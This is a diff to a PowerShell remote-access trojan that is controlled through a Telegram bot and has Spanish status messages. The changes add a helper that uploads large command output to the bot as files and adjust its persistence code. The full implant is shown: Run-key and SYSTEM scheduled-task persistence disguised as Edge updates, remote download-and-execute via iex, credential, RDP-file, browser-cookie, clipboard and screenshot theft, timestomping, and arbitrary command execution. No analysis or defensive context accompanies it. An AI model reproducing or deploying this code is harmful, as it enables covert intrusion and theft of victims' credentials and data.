@@ -12,6 +12,9 @@ $o="$d\off$em";$off=if(Test-Path $o){[int](Get-Content $o)}else{0}
 try{New-ItemProperty 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Run' -Name 'EdgeUpd' -PropertyType String -Force -Value ('conhost.exe --headless -- powershell -w h -nop -c "iex(iwr '''+$U+''' -UseBasicParsing).Content"')|Out-Null}catch{}
 function T($x){$i=0;while($i -lt $x.Length){&$CU -s --max-time 60 --data-urlencode "chat_id=$c" --data-urlencode "text=$($x.Substring($i,[Math]::Min(3500,$x.Length-$i)))" "$TG$tk/sendMessage"|Out-Null;$i+=3500;Start-Sleep -m 400}}
 function G($p){&$CU -s --max-time 180 -F "chat_id=$c" -F "document=@$p" "$TG$tk/sendDocument"|Out-Null}
+function SEND($y){if(-not $y){$y='(sin salida)'}
+ if($y.Length -lt 1200){T $y;return}
+ $f="$env:TEMP\o$(Get-Random).txt";$y|Out-File $f -Encoding UTF8;G $f;Remove-Item $f -Force}
 function WHO{$a=@();$a+=(whoami 2>&1|Out-String);$a+=(whoami /groups /fo csv /nh 2>&1|Out-String);$a+="os: $([Environment]::OSVersion.VersionString)";$a -join "`n"}
 function PR{$a=@();Get-Process -EA 0|%{if($_.Path){$a+="$($_.ProcessName) $($_.Id) $($_.Path)"}};$a -join "`n"}
 function SH{$a=@();$a+='-- shares --';$a+=(net share 2>&1|Out-String);$a+='-- use --';$a+=(net use 2>&1|Out-String);$a+='-- arp --';$a+=(arp -a);$a+='-- ip --';$a+=(ipconfig|Out-String);$a -join "`n"}
@@ -20,7 +23,7 @@ function ODBC{$a=@();foreach($k in 'HKLM:\SOFTWARE\ODBC\ODBC.INI','HKLM:\SOFTWAR
 function CRED{$a=@();$a+='-- use --';$a+=(net use 2>&1|Out-String);$a+='-- cmdkey --';$a+=(cmdkey /list 2>&1|Out-String);$a+='-- blobs --';(Get-ChildItem "$env:APPDATA\Microsoft\Credentials" -Force -EA 0|%{$_.Name}) -join "`n";$a+='-- rdp --';(Get-ChildItem C:\ -Include *.rdp -Recurse -EA 0|%{$_.FullName}) -join "`n";$a -join "`n"}
 function SV{(Get-Service -EA 0|?{$_.Name -match 'mssql|mysql|firebird|postgres|sybase|sqlany|sqlbrowser'}|%{"$($_.Name) $($_.Status)"}) -join "`n"}
 function PT{(netstat -ano|Select-String 'ESCUCHANDO|LISTENING') -join "`n"}
-function AV{$a=@();$a+='-- svc --';$a+=(sc query WinDefend 2>&1|Out-String);$a+='-- rtp --';$a+=(reg query "HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System" /v EnableLUA 2>&1|Out-String);$a+='-- excl --';$a+=(reg query "HKLM\SOFTWARE\Microsoft\Windows Defender\Exclusions\Paths" 2>&1|Out-String);$a -join "`n"}
+function AV{$a=@();$a+='-- svc --';$a+=(sc query WinDefend 2>&1|Out-String);$a+='-- uac --';$a+=(reg query "HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System" /v EnableLUA 2>&1|Out-String);$a+='-- excl --';$a+=(reg query "HKLM\SOFTWARE\Microsoft\Windows Defender\Exclusions\Paths" 2>&1|Out-String);$a -join "`n"}
 function US{(net user) -join "`n"}
 function BOF($u){$x=(&$CU -s --max-time 25 $u);if(-not $x){return 'vacio'};&([scriptblock]::Create(($x -join "`n")))}
 function TS($p){if(-not(Test-Path $p)){return 'no existe'};$i=Get-Item $p;$t=(Get-Date).AddDays(-45);$i.CreationTime=$t;$i.LastWriteTime=$t;$i.LastAccessTime=$t;'ok'}
@@ -44,8 +47,7 @@ $f="$env:TEMP\ck$(Get-Random).txt"
 ($js|ConvertFrom-Json).result.cookies|%{"$($_.domain)`tTRUE`t$($_.path)`t$($_.secure.ToString().ToUpper())`t$([int]$_.expires)`t$($_.name)`t$($_.value)"}|Out-File $f
 Remove-Item $tp -Recurse -Force;G $f;'ok'}
 function CB{Add-Type -AssemblyName System.Windows.Forms;try{[Windows.Forms.Clipboard]::GetText()}catch{'vacio'}}
-function PERSIST{&$CU -s -o "$d\svc.ps1" $U;$tr="powershell -w h -nop -c iex(gc '$d\svc.ps1' -Raw)";schtasks /create /f /sc onstart /ru SYSTEM /tn EdgeUpdS /tr $tr 2>&1|Out-Null;schtasks /create /f /sc minute /mo 20 /ru SYSTEM /tn EdgeUpdW /tr $tr 2>&1|Out-Null;'persist'}
-if($em -eq 0){try{if((whoami /groups /fo csv /nh 2>$null) -match 'S-1-5-32-544'){if(-not(schtasks /query /tn EdgeUpdW 2>$null)){PERSIST|Out-Null}}}catch{}}
+function PERSIST{&$CU -s -o "$d\svc.ps1" $U;$tr="powershell -w h -nop -c iex(gc '$d\svc.ps1' -Raw)";schtasks /create /f /sc onstart /ru SYSTEM /tn EdgeUpdS /tr $tr 2>&1|Out-String}
 Start-Sleep (Get-Random -Max $JM)
 T "vivo: $env:COMPUTERNAME / $env:USERNAME / $(Get-Date -f 's')"
 while($true){
@@ -55,35 +57,33 @@ $off=$u.update_id+1;$off|Set-Content $o
 if("$($u.message.chat.id)" -ne "$c"){continue}
 $x=$u.message.text;if(-not $x){continue}
 try{
-if($x -eq 'die'){T 'chau';Remove-ItemProperty 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Run' -Name EdgeUpd -EA 0;schtasks /delete /f /tn EdgeUpdS 2>&1|Out-Null;schtasks /delete /f /tn EdgeUpdW 2>&1|Out-Null;exit}
+if($x -eq 'die'){T 'chau';Remove-ItemProperty 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Run' -Name EdgeUpd -EA 0;schtasks /delete /f /tn EdgeUpdS 2>&1|Out-Null;exit}
 if($x -eq 'ss'){Add-Type -AssemblyName System.Windows.Forms,System.Drawing;$b=[Windows.Forms.SystemInformation]::VirtualScreen;$g=New-Object Drawing.Bitmap $b.Width,$b.Height;[Drawing.Graphics]::FromImage($g).CopyFromScreen($b.Left,$b.Top,0,0,$g.Size);$p="$d\s.jpg";$g.Save($p,[Drawing.Imaging.ImageFormat]::Jpeg);$g.Dispose();G $p;Remove-Item $p -Force;continue}
-if($x -eq 'who'){T (WHO);continue}
-if($x -eq 'sh'){T (SH);continue}
-if($x -eq 'dr'){T (DR);continue}
-if($x -eq 'odbc'){T (ODBC);continue}
-if($x -eq 'cred'){T (CRED);continue}
-if($x -eq 'pr'){T (PR);continue}
-if($x -eq 'sv'){T (SV);continue}
-if($x -eq 'pt'){T (PT);continue}
-if($x -eq 'av'){T (AV);continue}
-if($x -eq 'us'){T (US);continue}
+if($x -eq 'who'){SEND (WHO);continue}
+if($x -eq 'sh'){SEND (SH);continue}
+if($x -eq 'dr'){SEND (DR);continue}
+if($x -eq 'odbc'){SEND (ODBC);continue}
+if($x -eq 'cred'){SEND (CRED);continue}
+if($x -eq 'pr'){SEND (PR);continue}
+if($x -eq 'sv'){SEND (SV);continue}
+if($x -eq 'pt'){SEND (PT);continue}
+if($x -eq 'av'){SEND (AV);continue}
+if($x -eq 'us'){SEND (US);continue}
 if($x -eq 'cb'){T (CB);continue}
 if($x -eq 'clean'){T (CLEAN);continue}
-if($x -eq 'persist'){T (PERSIST);continue}
+if($x -eq 'persist'){SEND (PERSIST);continue}
 if($x -eq 'ck'){T (CK 'c');continue}
 if($x -eq 'cke'){T (CK 'e');continue}
-if($x.StartsWith('bof ')){T (BOF $x.Substring(4));continue}
+if($x.StartsWith('bof ')){SEND (BOF $x.Substring(4));continue}
 if($x.StartsWith('tun ')){T (TUN $x.Substring(4));continue}
 if($x.StartsWith('ts ')){T (TS $x.Substring(3));continue}
 if($x.StartsWith('get ')){G ($x.Substring(4) -replace '"','');continue}
 if($x.StartsWith('put ')){$k=$x.Substring(4);$n=$k.IndexOf(' ');&$CU -s -o ($k.Substring($n+1) -replace '"','') $k.Substring(0,$n);T 'ok';continue}
 if($x.StartsWith('run ')){&$CU -s -o "$d\k.ps1" $x.Substring(4);Start-Process conhost.exe -ArgumentList "--headless -- powershell -w h -nop -c `"iex(gc '$d\k.ps1' -Raw)`"" -WindowStyle Hidden;T 'ok';continue}
-if($x.StartsWith('esent ')){$k=$x.Substring(6);$n=$k.IndexOf('|');T (esentutl /y /vss $k.Substring(0,$n) /d $k.Substring($n+1) 2>&1|Out-String);continue}
-if($x.StartsWith('zip ')){$k=$x.Substring(4);$n=$k.IndexOf('|');T (7zr.exe a "-p$($k.Substring($n+1))" -mhe=on "$($k.Substring(0,$n)).7z" $k.Substring(0,$n) 2>&1|Out-String);continue}
+if($x.StartsWith('esent ')){$k=$x.Substring(6);$n=$k.IndexOf('|');SEND (esentutl /y /vss $k.Substring(0,$n) /d $k.Substring($n+1) 2>&1|Out-String);continue}
+if($x.StartsWith('zip ')){$k=$x.Substring(4);$n=$k.IndexOf('|');SEND (7zr.exe a "-p$($k.Substring($n+1))" -mhe=on "$($k.Substring(0,$n)).7z" $k.Substring(0,$n) 2>&1|Out-String);continue}
 if($x.StartsWith('sleep ')){Start-Sleep $x.Substring(6);T 'dormi';continue}
-$y=Invoke-Expression $x 2>&1|Out-String
-if(-not $y){$y='(sin salida)'}
-T $y
+SEND (Invoke-Expression $x 2>&1|Out-String)
 }catch{T ("ERR: "+$_.Exception.Message)}
 }
 Start-Sleep (Get-Random -Min 25 -Max 70)
